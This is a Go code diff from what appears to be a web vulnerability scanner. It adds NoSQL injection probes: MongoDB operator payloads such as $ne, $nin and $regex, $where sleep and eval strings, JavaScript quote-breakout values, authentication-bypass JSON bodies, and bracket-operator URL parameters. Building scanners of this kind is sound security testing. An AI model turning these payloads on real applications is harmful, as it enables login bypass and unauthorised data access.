@@ -35,23 +35,33 @@ func Probes(param string) []Probe {
 	}
 	return []Probe{
 		{Name: "ne_operator", Value: `{"$ne":null}`, Signal: "operator_injection", Mode: "query"},
+		{Name: "ne_empty_operator", Value: `{"$ne":""}`, Signal: "operator_injection", Mode: "query"},
 		{Name: "gt_operator", Value: `{"$gt":""}`, Signal: "operator_injection", Mode: "query"},
+		{Name: "lt_operator", Value: `{"$lt":"~"}`, Signal: "operator_injection", Mode: "query"},
+		{Name: "gte_operator", Value: `{"$gte":""}`, Signal: "operator_injection", Mode: "query"},
+		{Name: "nin_operator", Value: `{"$nin":["akca_nonexistent"]}`, Signal: "operator_injection", Mode: "query"},
 		{Name: "regex_operator", Value: `{"$regex":".*"}`, Signal: "regex_injection", Mode: "query"},
 		{Name: "where_js", Value: `{"$where":"this.password.match(/.*/)"}`, Signal: "where_injection", Mode: "query"},
 		{Name: "where_eval", Value: `{"$where":"(function(){throw new Error(\"AKCA_NOSQL_\"+(71*73)+\"_EVAL\")})()"}`, Signal: "where_eval_injection", Mode: "query"},
 		{Name: "where_sleep", Value: `{"$where":"sleep(5000)"}`, Signal: "timing_differential", Mode: "query"},
+		{Name: "js_sleep_breakout", Value: `';sleep(5000);//`, Signal: "timing_differential", Mode: "query"},
 		{Name: "json_where_sleep", Value: fmt.Sprintf(`{"%s":{"$where":"sleep(5000)"}}`, param), Signal: "timing_differential", Mode: "json_body", ContentType: "application/json"},
+		{Name: "json_where_js", Value: fmt.Sprintf(`{"%s":{"$where":"return true"}}`, param), Signal: "where_injection", Mode: "json_body", ContentType: "application/json"},
 		{Name: "or_operator", Value: buildOrOperatorJSON(param), Signal: "auth_bypass", Mode: "json_body", ContentType: "application/json"},
 		{Name: "exists_operator", Value: `{"$exists":true}`, Signal: "operator_injection", Mode: "query"},
 		{Name: "in_operator", Value: `{"$in":["admin","root","user"]}`, Signal: "operator_injection", Mode: "query"},
 		{Name: "expr_gt", Value: `{"$expr":{"$gt":["$password",""]}}`, Signal: "operator_injection", Mode: "query"},
 		{Name: "js_truthy", Value: `' || '1'=='1`, Signal: "js_injection", Mode: "query"},
+		{Name: "js_truthy_dquote", Value: `" || "1"=="1`, Signal: "js_injection", Mode: "query"},
+		{Name: "js_return_true", Value: `';return true;//`, Signal: "js_injection", Mode: "query"},
 		{Name: "json_login_bypass", Value: buildLoginBypassJSON(param), Signal: "auth_bypass", Mode: "json_body", ContentType: "application/json"},
 		{Name: "json_ne_bypass", Value: buildNEBypassJSON(param), Signal: "auth_bypass", Mode: "json_body", ContentType: "application/json"},
 		{Name: "json_gt_pair", Value: buildGTPairJSON(param), Signal: "auth_bypass", Mode: "json_body", ContentType: "application/json"},
 		{Name: "bracket_ne", Value: "", Signal: "bracket_injection", Mode: "bracket_query"},
 		{Name: "bracket_gt", Value: "", Signal: "bracket_injection", Mode: "bracket_query"},
 		{Name: "bracket_regex", Value: "", Signal: "bracket_injection", Mode: "bracket_query"},
+		{Name: "bracket_nin", Value: "", Signal: "bracket_injection", Mode: "bracket_query"},
+		{Name: "bracket_exists", Value: "", Signal: "bracket_injection", Mode: "bracket_query"},
 	}
 }
 
@@ -151,6 +161,22 @@ func buildOrOperatorJSON(param string) string {
 	return string(raw)
 }
 
+// BracketOperator maps a bracket_query probe name to its MongoDB query key and sample value.
+func BracketOperator(probeName string) (op, val string) {
+	switch probeName {
+	case "bracket_gt":
+		return "$gt", ""
+	case "bracket_regex":
+		return "$regex", ".*"
+	case "bracket_nin":
+		return "$nin", "akca"
+	case "bracket_exists":
+		return "$exists", "true"
+	default:
+		return "$ne", "akca"
+	}
+}
+
 // BracketProbeURL appends MongoDB bracket-operator query params.
 func BracketProbeURL(endpointURL, param, op string) (string, error) {
 	u, err := url.Parse(endpointURL)
@@ -159,10 +185,14 @@ func BracketProbeURL(endpointURL, param, op string) (string, error) {
 	}
 	q := u.Query()
 	switch op {
-	case "ne":
+	case "ne", "$ne":
 		q.Set(param+"[$ne]", "akca")
-	case "gt":
+	case "gt", "$gt":
 		q.Set(param+"[$gt]", "")
+	case "nin", "$nin":
+		q.Set(param+"[$nin]", "akca")
+	case "exists", "$exists":
+		q.Set(param+"[$exists]", "true")
 	default:
 		q.Set(param+"[$regex]", ".*")
 	}
